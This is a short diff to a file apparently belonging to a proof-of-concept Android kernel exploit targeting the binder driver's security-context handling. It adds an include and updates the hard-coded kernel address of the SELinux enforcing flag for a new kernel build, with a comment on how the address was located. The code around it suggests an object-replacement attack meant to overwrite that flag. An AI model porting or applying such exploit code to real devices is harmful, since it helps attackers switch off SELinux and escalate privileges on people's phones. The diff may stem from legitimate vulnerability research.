@@ -1,0 +1,21 @@
+diff --git a/poc/hwbinder-secctx-exploit/controlled_target.c b/poc/hwbinder-secctx-exploit/controlled_target.c
+index 87e8da8..caf6df9 100644
+--- a/poc/hwbinder-secctx-exploit/controlled_target.c
++++ b/poc/hwbinder-secctx-exploit/controlled_target.c
+@@ -2,6 +2,7 @@
+ #include <errno.h>
+ #include <fcntl.h>
+ #include <inttypes.h>
++#include <sys/types.h>
+ #include <linux/android/binder.h>
+ #include <stdbool.h>
+ #include <stdint.h>
+@@ -1339,7 +1340,7 @@ static bool retained_write_done;
+ 
+ #define REPLACE_WORKERS 192
+ #define REPLACE_MARKER UINT64_C(0x4444444444444444)
+-#define SELINUX_ENFORCING_ADDRESS UINT64_C(0xffffff8009971668)
++#define SELINUX_ENFORCING_ADDRESS UINT64_C(0xffffff8009969668) /* PS7331.4494N kernel (built 2026-11-05): enforcing_setup+sel_write_enforce anchors; was 0xffffff8009971668 for 4460N/4463N */
+ 
+ struct replace_worker {
+     pthread_t thread;
